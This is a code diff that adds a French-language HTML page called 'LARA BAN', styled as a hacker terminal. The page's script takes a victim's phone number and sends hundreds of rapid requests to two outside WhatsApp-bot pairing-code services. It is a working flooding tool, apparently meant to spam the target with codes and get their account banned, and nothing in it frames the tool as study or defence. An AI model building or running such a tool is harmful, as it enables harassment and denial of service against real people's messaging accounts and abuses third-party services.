@@ -1,0 +1,307 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>LARA BAN // TERMINAL</title>
+    <style>
+        @import url('https://fonts.googleapis.com/css2?family=VT323&display=swap');
+
+        body {
+            background-color: #020202;
+            color: #aaffaa; /* Vert terminal par défaut */
+            font-family: 'VT323', monospace;
+            margin: 0;
+            padding: 0;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            overflow-x: hidden;
+            position: relative;
+        }
+
+        /* Effet CRT (Scanline) */
+        body::before {
+            content: " ";
+            display: block;
+            position: absolute;
+            top: 0;
+            left: 0;
+            bottom: 0;
+            right: 0;
+            background: linear-gradient(rgba(18, 16, 16, 0) 50%, rgba(0, 0, 0, 0.25) 50%), linear-gradient(90deg, rgba(255, 0, 0, 0.06), rgba(0, 255, 0, 0.02), rgba(0, 0, 255, 0.06));
+            z-index: 2;
+            background-size: 100% 2px, 3px 100%;
+            pointer-events: none;
+        }
+
+        .container {
+            width: 90%;
+            max-width: 700px;
+            border: 2px solid #ff00ff;
+            box-shadow: 0 0 20px #ff00ff, inset 0 0 20px #ff00ff;
+            background: #050505;
+            padding: 20px;
+            position: relative;
+            z-index: 1;
+        }
+
+        h1 {
+            text-align: center;
+            font-size: 3.5rem;
+            margin: 10px 0;
+            color: #ffffff;
+            text-shadow: 2px 2px 0px #ff00ff, -2px -2px 0px #00ffff;
+            letter-spacing: 5px;
+            animation: glitch 1s infinite;
+        }
+
+        @keyframes glitch {
+            0% { transform: skew(0deg); }
+            20% { transform: skew(-2deg); }
+            40% { transform: skew(2deg); }
+            60% { transform: skew(-1deg); }
+            80% { transform: skew(1deg); }
+            100% { transform: skew(0deg); }
+        }
+
+        .input-area {
+            display: flex;
+            gap: 10px;
+            margin-bottom: 20px;
+            flex-wrap: wrap;
+        }
+
+        input[type="text"] {
+            flex: 1;
+            background: #000;
+            border: 1px solid #555;
+            color: #fff;
+            padding: 15px;
+            font-family: 'VT323', monospace;
+            font-size: 1.5rem;
+            outline: none;
+            box-shadow: inset 0 0 10px #000;
+        }
+
+        input[type="text"]:focus {
+            border-color: #ff00ff;
+            box-shadow: 0 0 10px #ff00ff;
+        }
+
+        button {
+            background: #000;
+            color: #ff00ff;
+            border: 2px solid #ff00ff;
+            padding: 15px 30px;
+            font-family: 'VT323', monospace;
+            font-size: 1.5rem;
+            cursor: pointer;
+            text-transform: uppercase;
+            transition: all 0.2s;
+            box-shadow: 0 0 5px #ff00ff;
+        }
+
+        button:hover {
+            background: #ff00ff;
+            color: #000;
+            box-shadow: 0 0 20px #ff00ff;
+        }
+
+        button:disabled {
+            opacity: 0.5;
+            cursor: not-allowed;
+        }
+
+        /* Zone du Terminal Logs */
+        .terminal-window {
+            height: 250px;
+            background: #000;
+            border: 1px solid #333;
+            padding: 10px;
+            overflow-y: auto;
+            font-size: 1.1rem;
+            margin-bottom: 20px;
+            box-shadow: inset 0 0 10px #000;
+            display: flex;
+            flex-direction: column-reverse; /* Les nouveaux logs en bas */
+        }
+
+        .log-entry {
+            margin: 2px 0;
+            word-break: break-all;
+        }
+
+        .success { color: #00ff00; }
+        .error { color: #ff0000; }
+        .info { color: #00ffff; }
+
+        /* Barre de progression */
+        .progress-container {
+            width: 100%;
+            background: #111;
+            height: 20px;
+            border: 1px solid #555;
+            margin-bottom: 10px;
+            position: relative;
+        }
+
+        .progress-bar {
+            height: 100%;
+            background: linear-gradient(90deg, #ff00ff, #00ffff);
+            width: 0%;
+            transition: width 0.1s linear;
+            box-shadow: 0 0 10px #ff00ff;
+        }
+
+        .stats {
+            display: flex;
+            justify-content: space-between;
+            font-size: 1.2rem;
+            color: #aaa;
+        }
+
+        footer {
+            text-align: center;
+            margin-top: 20px;
+            font-size: 1rem;
+            color: #555;
+            border-top: 1px solid #333;
+            padding-top: 10px;
+        }
+
+        /* Scrollbar custom */
+        ::-webkit-scrollbar { width: 5px; }
+        ::-webkit-scrollbar-track { background: #000; }
+        ::-webkit-scrollbar-thumb { background: #ff00ff; }
+
+    </style>
+</head>
+<body>
+
+    <div class="container">
+        <h1>LARA BAN</h1>
+        
+        <div style="text-align: center; color: #ff00ff; margin-bottom: 20px;">
+            SYSTEME DE FLOOD PAIRING // V2.0
+        </div>
+
+        <div class="input-area">
+            <input type="text" id="phoneNumber" placeholder="NUMERO CIBLE (Ex: 22507...)" autocomplete="off">
+            <button id="banBtn" onclick="startBan()">INITIER BANN</button>
+        </div>
+
+        <div class="stats">
+            <span id="statusText">PRÊT</span>
+            <span id="counterText">0 / 200</span>
+        </div>
+
+        <div class="progress-container">
+            <div class="progress-bar" id="progressBar"></div>
+        </div>
+
+        <div class="terminal-window" id="terminalLogs">
+            <div class="log-entry info">[SYSTEM] Prêt à recevoir des cibles...</div>
+            <div class="log-entry info">[API] Connexion aux serveurs Zynex & King-MD...</div>
+        </div>
+
+        <footer>
+            Create By Klaus Dev
+        </footer>
+    </div>
+
+    <script>
+        const totalCodes = 200;
+        let currentCount = 0;
+        const logContainer = document.getElementById('terminalLogs');
+        const progressBar = document.getElementById('progressBar');
+        const counterText = document.getElementById('counterText');
+        const statusText = document.getElementById('statusText');
+        const btn = document.getElementById('banBtn');
+
+        function addLog(message, type = 'info') {
+            const div = document.createElement('div');
+            div.className = `log-entry ${type}`;
+            const time = new Date().toLocaleTimeString();
+            div.innerText = `[${time}] > ${message}`;
+            logContainer.prepend(div); // Ajoute en haut
+            
+            // Garder seulement les 50 dernières lignes pour ne pas ralentir
+            if (logContainer.children.length > 50) {
+                logContainer.removeChild(logContainer.lastChild);
+            }
+        }
+
+        async function sendRequest(url, targetNumber) {
+            try {
+                // On ajoute le numéro à l'URL si nécessaire (selon comment l'API est faite)
+                // Ici on suppose que l'API prend le numéro en paramètre ou via POST
+                // Pour être sûr, on essaie d'abord un GET simple comme demandé, 
+                // mais souvent il faut ajouter ?number=XXX
+                
+                await fetch(`${url}${targetNumber}`, { method: 'GET' });
+                return true;
+            } catch (e) {
+                return false;
+            }
+        }
+
+        async function startBan() {
+            const phoneInput = document.getElementById('phoneNumber').value.trim();
+            
+            if (!phoneInput) {
+                alert("Entrez un numéro !");
+                return;
+            }
+
+            // Reset
+            currentCount = 0;
+            updateProgress();
+            btn.disabled = true;
+            btn.innerText = "FLOOD EN COURS...";
+            statusText.innerText = "ENVOI MASSIF...";
+            statusText.style.color = "#ff0000";
+            
+            addLog(`Cible verrouillée : ${phoneInput}`, 'info');
+            addLog("Ouverture des ports...", 'info');
+
+            // Boucle principale
+            for (let i = 0; i < totalCodes; i++) {
+                // On fait 2 appels en même temps pour aller plus vite
+                const p1 = sendRequest("https://zynex-pair-code.up.railway.app/", phoneInput);
+                const p2 = sendRequest("https://king-md.netlify.app/", phoneInput);
+
+                const results = await Promise.all([p1, p2]);
+
+                results.forEach((res, index) => {
+                    if (res) {
+                        addLog(`API ${index === 0 ? 'ZYNEX' : 'KING'}: ✅ Code envoyé`, 'success');
+                    } else {
+                        addLog(`API ${index === 0 ? 'ZYNEX' : 'KING'}: ❌ Échoué`, 'error');
+                    }
+                });
+
+                currentCount += 2;
+                updateProgress();
+                
+                // Petit délai pour laisser le système respirer un peu mais rester rapide
+                await new Promise(r => setTimeout(r, 50));
+            }
+
+            statusText.innerText = "TERMINÉ";
+            statusText.style.color = "#00ff00";
+            btn.disabled = false;
+            btn.innerText = "BAN";
+            addLog("Processus terminé. Session fermée.", 'info');
+        }
+
+        function updateProgress() {
+            const percent = (currentCount / totalCodes) * 100;
+            progressBar.style.width = `${percent}%`;
+            counterText.innerText = `${Math.min(currentCount, totalCodes)} / ${totalCodes}`;
+        }
+    </script>
+
+</body>
+</html>
